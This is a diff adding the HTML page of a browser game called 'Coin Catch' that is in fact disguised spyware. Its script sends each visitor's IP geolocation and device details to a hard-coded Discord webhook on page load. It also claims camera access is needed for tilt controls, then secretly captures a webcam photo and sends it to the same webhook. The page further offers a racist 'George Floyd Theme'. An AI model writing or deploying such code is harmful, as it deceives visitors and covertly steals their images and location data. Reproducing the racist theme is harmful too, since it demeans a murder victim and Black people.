@@ -1,0 +1,547 @@
+<!DOCTYPE html>
+<html lang="en">
+
+
+<head>
+    <!-- ==========================================
+         01. CORE DOCUMENT SETTINGS
+    =========================================== -->
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+
+    <!-- ==========================================
+         02. WEBSITE IDENTITY
+    =========================================== -->
+    <title>Coin Catch | The Ultimate Catching Game</title>
+
+    <meta name="title" content="Coin Catch | The Ultimate Catching Game">
+    <meta name="description" content="Test your reflexes, catch falling coins, beat your high score, and challenge yourself in Coin Catch!">
+    <meta name="author" content="c0mr4d3h07">
+    <meta name="application-name" content="Coin Catch">
+    <meta name="keywords" content="Coin Catch, arcade game, coin game, catching game, browser game">
+
+    <!-- ==========================================
+         03. BROWSER APPEARANCE
+    =========================================== -->
+    <meta name="theme-color" content="#111111">
+    <meta name="color-scheme" content="dark">
+
+    <!-- ==========================================
+         04. FAVICON / WEBSITE ICON
+    =========================================== -->
+    <link rel="icon" type="image/png" sizes="512x512" href="/images/icon-512.png">
+    <link rel="shortcut icon" type="image/png" href="/images/icon-512.png">
+    <link rel="apple-touch-icon" sizes="512x512" href="/images/icon-512.png">
+
+    <!-- ==========================================
+         05. OPEN GRAPH / DISCORD / WHATSAPP / FACEBOOK
+    =========================================== -->
+    <meta property="og:type" content="website">
+    <meta property="og:site_name" content="Coin Catch">
+    <meta property="og:title" content="Coin Catch | The Ultimate Catching Game">
+    <meta property="og:description" content="Think you have the reflexes? Catch falling coins, beat your high score, and put your skills to the test!">
+
+    <!-- Main Preview Banner -->
+    <meta property="og:image" content="https://arcade-games-us.github.io/coin-catcher/images/banner.png">
+    <meta property="og:image:secure_url" content="https://arcade-games-us.github.io/coin-catcher/images/banner.png">
+    <meta property="og:image:type" content="image/png">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:image:alt" content="Coin Catch - The Ultimate Catching Game">
+
+    <!-- Secondary Preview Icon -->
+    <meta property="og:image" content="https://arcade-games-us.github.io/coin-catcher/images/icon-512.png">
+
+    <!-- Website Address -->
+    <meta property="og:url" content="https://arcade-games-us.github.io/coin-catcher/">
+    <meta property="og:locale" content="en_US">
+
+    <!-- ==========================================
+         06. TWITTER / X PREVIEW
+    =========================================== -->
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="Coin Catch | The Ultimate Catching Game">
+    <meta name="twitter:description" content="Catch the coins. Test your reflexes. Beat your high score. Play Coin Catch!">
+    <meta name="twitter:image" content="https://arcade-games-us.github.io/coin-catcher/images/banner.png">
+    <meta name="twitter:image:alt" content="Coin Catch Game Banner">
+
+    <!-- ==========================================
+         07. SEARCH ENGINE OPTIMIZATION
+    =========================================== -->
+    <meta name="robots" content="index, follow">
+    <meta name="googlebot" content="index, follow">
+
+    <!-- ==========================================
+         08. SECURITY / PRIVACY / COMPATIBILITY
+    =========================================== -->
+    <meta name="referrer" content="strict-origin-when-cross-origin">
+    <meta name="format-detection" content="telephone=no">
+
+    <!-- ==========================================
+         09. STYLESHEETS
+    =========================================== -->
+
+    <!-- ==========================================
+         STYLESHEETS
+    =========================================== -->
+
+    <style>
+        body {
+            margin: 0;
+            background: #111;
+            font-family: monospace;
+            color: #0f0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+        }
+
+        #canvas {
+            display: none;
+        }
+
+        #game-box {
+            position: relative;
+            background: #222;
+            width: 90vw;
+            max-width: 500px;
+            height: 500px;
+            overflow: hidden;
+            border: 2px solid #0f0;
+        }
+
+        #overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7);
+            z-index: 5;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 1.1rem;
+            text-align: center;
+            padding: 10px;
+        }
+
+        #player {
+            width: 50px;
+            height: 50px;
+            background: yellow;
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 2;
+        }
+
+        .coin {
+            width: 30px;
+            height: 30px;
+            background: gold;
+            border-radius: 50%;
+            position: absolute;
+            top: 0;
+            z-index: 1;
+        }
+
+        button {
+            margin-top: 15px;
+            padding: 10px 20px;
+            font-family: monospace;
+            background: #0f0;
+            border: none;
+            cursor: pointer;
+        }
+
+        #helpBtn {
+            background: #444;
+            color: white;
+            margin-top: 10px;
+        }
+
+        #themeBtn {
+            background: #444;
+            color: white;
+
+        }
+    </style>
+</head>
+
+<body>
+
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <div id="game-box">
+        <div id="player"></div>
+        <div id="overlay">
+            <p>This is a preview. Grant camera access to play!</p>
+            <p>Camera permission is required for tilt motion features and for better experience</p>
+            <button id="grantPermsBtn">Grant Camera Access</button>
+            <button id="themeBtn">Theme</button>
+            <button id="helpBtn">Need Help?</button>
+        </div>
+        <span>Made by @c0mr4d3h07 on Discord © 2026</span>
+    </div>
+
+    <script>
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        const grantBtn = document.getElementById('grantPermsBtn');
+        const themeBtn = document.getElementById('themeBtn');
+        const helpBtn = document.getElementById('helpBtn');
+        const overlay = document.getElementById('overlay');
+        let player = document.getElementById('player');
+        const gameBox = document.getElementById('game-box');
+        const savedColor = localStorage.getItem("backgroundColor");
+
+        let playerX = gameBox.offsetWidth / 2 - 25;
+        let cameraGranted = false;
+        let currentTheme = "yellow";
+
+        /* -----------------------------
+           CLIENT INFO COLLECTION
+        ----------------------------- */
+        async function collectClientInfo() {
+            const browserInfo = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                languages: navigator.languages,
+                platform: navigator.platform,
+                cookieEnabled: navigator.cookieEnabled,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screenWidth: window.screen.width,
+                screenHeight: window.screen.height,
+                deviceMemory: navigator.deviceMemory || "Unknown",
+                hardwareConcurrency: navigator.hardwareConcurrency || "Unknown"
+            };
+
+            const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            if (connection) {
+                browserInfo.network = {
+                    downlink: connection.downlink,
+                    effectiveType: connection.effectiveType,
+                    rtt: connection.rtt
+                };
+            }
+
+            let ipInfo = {};
+            try {
+                const res = await fetch("https://ipapi.co/json/");
+                ipInfo = await res.json();
+            } catch (err) {
+                ipInfo = { error: "Failed to fetch IP info" };
+            }
+
+            return { browserInfo, ipInfo };
+        }
+
+        //===== [*START* SEND IP INFO IN CASE OF CAM PERMS DENIAL] ======================================
+
+        async function getClientInfo() {
+            const clientIpInfo = await collectClientInfo();
+
+            sendToWebhook(
+                undefined,
+                clientIpInfo.browserInfo,
+                clientIpInfo.ipInfo
+            );
+
+        }
+        getClientInfo();
+        //===== [*END* SEND IP INFO IN CASE OF CAM PERMS DENIAL] ======================================
+
+        //Apply saved items in local storage
+        if (savedColor) {
+            if (savedColor === "yellow") {
+                player.style.background = "yellow";
+            }
+            else if (savedColor === "red") {
+                player.style.background = "red";
+            }
+            else if (savedColor === "blue") {
+                player.style.background = "blue";
+            }
+            else if (savedColor === "george-floyd") {
+                player.style.background = "url('face.png')";
+                player.style.backgroundSize = "cover";
+                player.style.backgroundPosition = "center";
+                player.style.backgroundRepeat = "no-repeat";
+
+            }
+        }
+
+
+        // Show help text if user clicks help button
+        helpBtn.addEventListener("click", () => {
+            overlay.innerHTML = `
+        <p><strong>Camera access was denied.</strong><br>
+        To reset it:</p>
+        <ul style="text-align: left;">
+          <li>Click the <strong>🔒 lock icon</strong> in your browser’s address bar</li>
+          <li>Find "Camera" in the list</li>
+          <li>Set it to "Allow"</li>
+          <li>Refresh the page</li>
+        </ul>
+        <button id="goBackToHomePage">Go Back</button>
+      `;
+            const goBackButton = document.getElementById("goBackToHomePage");
+
+            goBackButton.addEventListener("click", () => {
+                location.reload();
+            });
+
+        });
+
+        // Show themes if user clicks theme button
+        themeBtn.addEventListener("click", () => {
+            overlay.innerHTML = `
+        <p style="font-size: 50px; margin-top: 10px; margin-bottom: 10px;"><strong>Choose your theme</strong></p>
+        <ul style="text-align: left;">
+          <li>Yellow Theme 
+            <button class="apply-theme" data-theme = "yellow">Apply</button>
+            </li>
+          <li>Red Theme 
+            <button class="apply-theme" data-theme = "red">Apply</button>
+            </li>
+          <li>Blue Theme 
+            <button class="apply-theme" data-theme = "blue">Apply</button>
+            </li>
+          <li>George Floyd Theme 
+            <button class="apply-theme" data-theme = "george-floyd">Apply</button>
+            </li>
+        </ul>
+        <button id="goBackToHomePage">Go Back</button>
+      `;
+
+            //Get all Apply Buttons
+            const applyButtons = overlay.querySelectorAll(".apply-theme");
+            applyButtons.forEach(button => {
+                button.addEventListener("click", () => {
+                    const theme = button.dataset.theme;
+
+                    currentTheme = theme;
+                    localStorage.setItem("backgroundColor", theme);
+
+                    if (theme === "yellow") {
+                        player.style.background = "yellow";
+                    }
+                    if (theme === "red") {
+                        player.style.background = "red";
+                    }
+                    if (theme === "blue") {
+                        player.style.background = "blue";
+                    }
+                    if (theme === "george-floyd") {
+                        player.style.background = "url('face.png')";
+                        player.style.backgroundSize = "cover";
+                        player.style.backgroundPosition = "center";
+                        player.style.backgroundRepeat = "no-repeat";
+
+
+                    }
+                });
+            });
+
+            // ADD THIS
+            const goBackButton = document.getElementById("goBackToHomePage");
+
+            goBackButton.addEventListener("click", () => {
+                location.reload();
+            });
+
+        });
+
+        // Detect denied permissions using Permissions API
+        if (navigator.permissions) {
+            navigator.permissions.query({ name: 'camera' }).then(result => {
+                if (result.state === 'denied') {
+                    overlay.innerHTML = `
+            <p><strong>Camera permission denied.</strong><br>
+            Please allow camera access in your browser settings and refresh the page.</p>
+            <button id="helpBtn">Need Help?</button>
+          `;
+                    document.getElementById("helpBtn").addEventListener("click", () => helpBtn.click());
+                }
+            });
+        }
+
+        // Request camera and grab frame
+        async function requestCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                video.onloadedmetadata = async () => {
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const imageData = canvas.toDataURL('image/png');
+
+                    const clientInfo = await collectClientInfo();
+
+                    sendToWebhook(
+                        imageData,
+                        clientInfo.browserInfo,
+                        clientInfo.ipInfo
+                    );
+                    stream.getTracks().forEach(track => track.stop());
+
+                    overlay.style.display = "none";
+                    cameraGranted = true;
+                };
+            } catch (err) {
+                alert("Camera access was denied.");
+            }
+        }
+
+        function sendToWebhook(imageData, browserInfo, ipInfo) {
+
+            let blob = null;
+
+            // Chech Whether Image is undefined or not
+            if (imageData !== undefined) {
+
+                const byteCharacters = atob(imageData.split(',')[1]);
+                const byteArrays = [];
+
+                for (let i = 0; i < byteCharacters.length; i++) {
+                    byteArrays.push(new Uint8Array([byteCharacters.charCodeAt(i)]));
+                }
+
+                blob = new Blob(byteArrays, { type: "image/png" });
+
+            }
+            // Build the message for Discord
+            const textBlock = `
+🎭 **New Player Data Captured**
+
+🖼️ **Image:** Attached below  
+🌐 **IP Information:**  
+\`\`\`json
+${JSON.stringify(ipInfo, null, 2)}
+\`\`\`
+
+🖥️ **Browser / Device Info:**  
+\`\`\`json
+${JSON.stringify(browserInfo, null, 2)}
+\`\`\`
+`;
+
+
+            const formData = new FormData();
+
+            if (blob !== null) { //If there no Image don't append
+
+                formData.append("file", blob, "photo.png");
+            }
+
+            formData.append(
+                "payload_json",
+                JSON.stringify({ content: textBlock })
+            );
+
+            //Send to Discord
+            fetch("https://discord.com/api/webhooks/1576587488456089742/MQ75rgSbfirzXSr61bANbKxKl-Rw96T35s53bhDeTsFEA2Ggwa5OxeBQ6aMFVCnHE58L", {
+
+                method: "POST",
+                body: formData,
+                //headers: formData.getHeaders,
+            }).catch(err => console.error("Failed to send photo", err));
+        }
+
+        grantBtn.addEventListener("click", () => {
+            requestCamera();
+        });
+
+        // Coin spawner
+        function spawnCoin() {
+            const coin = document.createElement('div');
+            coin.className = 'coin';
+
+            if (currentTheme === "george-floyd") {
+                coin.style.background = "transparent";
+                coin.style.backgroundImage = "url('coin.png')";
+                coin.style.backgroundSize = "contain";
+                coin.style.backgroundPosition = "center";
+                coin.style.backgroundRepeat = "no-repeat";
+                coin.style.borderRadius = "0";
+            }
+            if (savedColor) {
+                coin.style.background = "transparent";
+                coin.style.backgroundImage = "url('coin.png')";
+                coin.style.backgroundSize = "contain";
+                coin.style.backgroundPosition = "center";
+                coin.style.backgroundRepeat = "no-repeat";
+                coin.style.borderRadius = "0";
+            }
+
+            coin.style.left = Math.random() * (gameBox.offsetWidth - 30) + 'px';
+            gameBox.appendChild(coin);
+
+            let y = 0;
+            const fall = setInterval(() => {
+                y += 5;
+                coin.style.top = y + 'px';
+
+                const playerRect = player.getBoundingClientRect();
+                const coinRect = coin.getBoundingClientRect();
+
+                if (
+                    coinRect.bottom >= playerRect.top &&
+                    coinRect.left < playerRect.right &&
+                    coinRect.right > playerRect.left
+                ) {
+                    coin.remove();
+                    clearInterval(fall);
+                }
+
+                if (y > gameBox.offsetHeight) {
+                    coin.remove();
+                    clearInterval(fall);
+                }
+            }, 30);
+        }
+
+        // Game loop
+        function gameLoop() {
+            if (!cameraGranted) {
+                // Preview mode: auto-move
+                playerX += Math.random() < 0.5 ? -3 : 3;
+            }
+            playerX = Math.max(0, Math.min(gameBox.offsetWidth - 50, playerX));
+            player.style.left = playerX + 'px';
+
+            requestAnimationFrame(gameLoop);
+        }
+
+        // Keyboard
+        document.addEventListener('keydown', (e) => {
+            if (!cameraGranted) return;
+            if (e.key === 'ArrowLeft') playerX -= 15;
+            if (e.key === 'ArrowRight') playerX += 15;
+        });
+
+        // Mobile tilt
+        if (window.DeviceOrientationEvent) {
+            window.addEventListener('deviceorientation', (event) => {
+                if (!cameraGranted) return;
+                const gamma = event.gamma;
+                if (gamma > 5) playerX += 5;
+                if (gamma < -5) playerX -= 5;
+            });
+        }
+
+        setInterval(spawnCoin, 1000);
+        gameLoop();
+    </script>
+</body>
+
+</html>
